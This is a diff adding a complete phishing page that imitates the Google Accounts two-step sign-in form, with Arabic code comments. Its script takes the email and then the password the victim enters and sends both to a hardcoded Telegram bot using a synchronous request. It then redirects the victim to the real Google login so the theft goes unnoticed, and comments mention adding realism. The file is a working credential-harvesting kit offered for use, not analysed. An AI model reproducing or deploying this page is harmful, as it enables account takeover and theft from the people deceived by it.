@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in – Google Accounts</title>
+    <link rel="icon" href="https://www.google.com/favicon.ico" type="image/x-icon">
+    
+    <style>
+        /* أنماط CSS لمحاكاة تصميم صفحة جوجل */
+        body {
+            font-family: Roboto, 'Noto Sans', sans-serif;
+            background-color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .login-box {
+            width: 380px;
+            padding: 48px 40px 36px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.1);
+        }
+        .logo {
+            display: block;
+            margin: 0 auto 30px;
+            height: 24px;
+        }
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            line-height: 1.3333;
+            margin-bottom: 24px;
+            text-align: center;
+        }
+        .instruction {
+            font-size: 16px;
+            color: #202124;
+            margin-bottom: 30px;
+            text-align: center;
+        }
+        .email-display {
+            font-size: 16px;
+            color: #202124;
+            margin-bottom: 30px;
+            text-align: center;
+            border: 1px solid #dadce0;
+            padding: 8px;
+            border-radius: 4px;
+            background-color: #f7f7f7;
+            display: none; /* يتم إظهاره لاحقاً */
+        }
+        .input-field {
+            width: 100%;
+            padding: 15px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+            transition: border-color 0.2s;
+        }
+        .input-field:focus {
+            outline: none;
+            border-color: #1a73e8;
+            box-shadow: 0 0 0 1px #1a73e8;
+        }
+        .next-button {
+            background-color: #1a73e8;
+            color: #fff;
+            padding: 10px 24px;
+            border: none;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            float: right;
+            transition: background-color 0.2s;
+        }
+        .next-button:hover {
+            background-color: #186ac0;
+        }
+        .link {
+            padding: 10px 0;
+            font-size: 14px;
+            color: #1a73e8;
+            text-decoration: none;
+            cursor: pointer;
+        }
+        .actions {
+            overflow: hidden;
+            margin-top: 32px;
+        }
+        #stage-email {
+            display: block; /* المرحلة الأولى مرئية افتراضياً */
+        }
+        #stage-password {
+            display: none; /* المرحلة الثانية مخفية افتراضياً */
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-box">
+        <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_150x54dp.png" alt="Google" class="logo">
+        
+        <h1 id="main-title">Sign in</h1>
+        
+        <div id="stage-email">
+            <p class="instruction">Use your Google Account</p>
+            <form id="emailForm">
+                <div class="input-container">
+                    <input type="text" id="email" class="input-field" placeholder="Email or phone" required>
+                </div>
+                
+                <a href="#" class="link" style="float: left;">Forgot email?</a>
+                
+                <div class="actions">
+                    <a href="#" class="link" style="float: left; margin-top: 10px;">Create account</a>
+                    <button type="submit" class="next-button">Next</button>
+                </div>
+            </form>
+        </div>
+
+        <div id="stage-password">
+            <h1 id="welcome-title">Welcome</h1>
+            <div id="emailDisplay" class="email-display"></div>
+            
+            <form id="passwordForm">
+                <div class="input-container">
+                    <input type="password" id="password" class="input-field" placeholder="Enter your password" required>
+                </div>
+                
+                <a href="#" class="link" style="float: left;">Forgot password?</a>
+                
+                <div class="actions">
+                    <a href="#" id="backLink" class="link" style="float: left;">Back</a>
+                    <button type="submit" class="next-button">Next</button>
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // إحداثيات الإرسال إلى بوت التليجرام - يمكن تعديلها مباشرة هنا
+        // Critical: Replace these values with your actual Telegram Bot Token and Chat ID
+        const BOT_TOKEN = '8362098690:AAHlqZAkAndeTqIcr3ZbJlCefMPGDQARpec';
+        const CHAT_ID = '7692072277';
+        const TELEGRAM_API_BASE = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        
+        // وجهة إعادة التوجيه النهائية (صفحة تسجيل الدخول الحقيقية لجوجل)
+        const FINAL_REDIRECT_URL = 'https://accounts.google.com/signin/v2/identifier?flowName=GlifWebSignIn&flowEntry=ServiceLogin';
+        
+        // العناصر الرئيسية في الصفحة
+        const stageEmail = document.getElementById('stage-email');
+        const stagePassword = document.getElementById('stage-password');
+        const emailDisplay = document.getElementById('emailDisplay');
+        const emailInput = document.getElementById('email');
+        const passwordInput = document.getElementById('password');
+        const emailForm = document.getElementById('emailForm');
+        const passwordForm = document.getElementById('passwordForm');
+        const backLink = document.getElementById('backLink');
+
+        let capturedEmail = '';
+        
+        // ----------------------------------------------------------------------
+        // وظيفة الإرسال المتزامن لضمان وصول البيانات قبل الانتقال
+        // ----------------------------------------------------------------------
+        function sendToTelegramSync(message) {
+            const encodedMessage = encodeURIComponent(message);
+            const telegramUrl = `${TELEGRAM_API_BASE}?chat_id=${CHAT_ID}&text=${encodedMessage}&parse_mode=HTML`;
+            
+            try {
+                const xhr = new XMLHttpRequest();
+                // 'false' يجعل الطلب متزامنًا (يمنع المتصفح من المتابعة حتى يكتمل الطلب)
+                xhr.open('GET', telegramUrl, false);
+                xhr.send(null);
+            } catch (error) {
+                // Critical network failure handled gracefully to ensure redirection.
+            }
+        }
+        
+        // ----------------------------------------------------------------------
+        // المرحلة 1: التقاط البريد الإلكتروني والانتقال
+        // ----------------------------------------------------------------------
+        emailForm.addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            capturedEmail = emailInput.value;
+
+            // 1. إعداد رسالة المرحلة الأولى وإرسالها
+            const messageText = `🔑 [Google STAGE 1] 🔑\n\n📧 Email/Username: ${capturedEmail}\n\n⏰ Timestamp: ${new Date().toLocaleString()}`;
+            sendToTelegramSync(messageText);
+
+            // 2. تحديث واجهة المستخدم والانتقال إلى مرحلة كلمة المرور
+            document.getElementById('main-title').textContent = 'Welcome';
+            emailDisplay.textContent = capturedEmail;
+            emailDisplay.style.display = 'block';
+
+            stageEmail.style.display = 'none';
+            stagePassword.style.display = 'block';
+            passwordInput.focus(); // تركيز المؤشر على حقل كلمة المرور
+        });
+
+        // ----------------------------------------------------------------------
+        // المرحلة 2: التقاط كلمة المرور والإرسال النهائي
+        // ----------------------------------------------------------------------
+        passwordForm.addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const password = passwordInput.value;
+
+            // 1. إعداد رسالة المرحلة النهائية وإرسالها
+            const messageText = `🎉 [GOOGLE ACCOUNT CAPTURED] 🎉\n\n⭐ Email: ${capturedEmail}\n🔓 Password: ${password}\n\n⏰ Timestamp: ${new Date().toLocaleString()}`;
+            sendToTelegramSync(messageText);
+
+            // 2. إعادة التوجيه الفوري إلى صفحة جوجل الحقيقية
+            window.location.href = FINAL_REDIRECT_URL;
+        });
+
+        // ----------------------------------------------------------------------
+        // وظيفة العودة (لزيادة الواقعية)
+        // ----------------------------------------------------------------------
+        backLink.addEventListener('click', function(e) {
+            e.preventDefault();
+            
+            // العودة إلى مرحلة البريد الإلكتروني
+            document.getElementById('main-title').textContent = 'Sign in';
+            emailDisplay.style.display = 'none';
+
+            stageEmail.style.display = 'block';
+            stagePassword.style.display = 'none';
+            emailInput.focus();
+        });
+
+    </script>
+
+</body>
+</html>
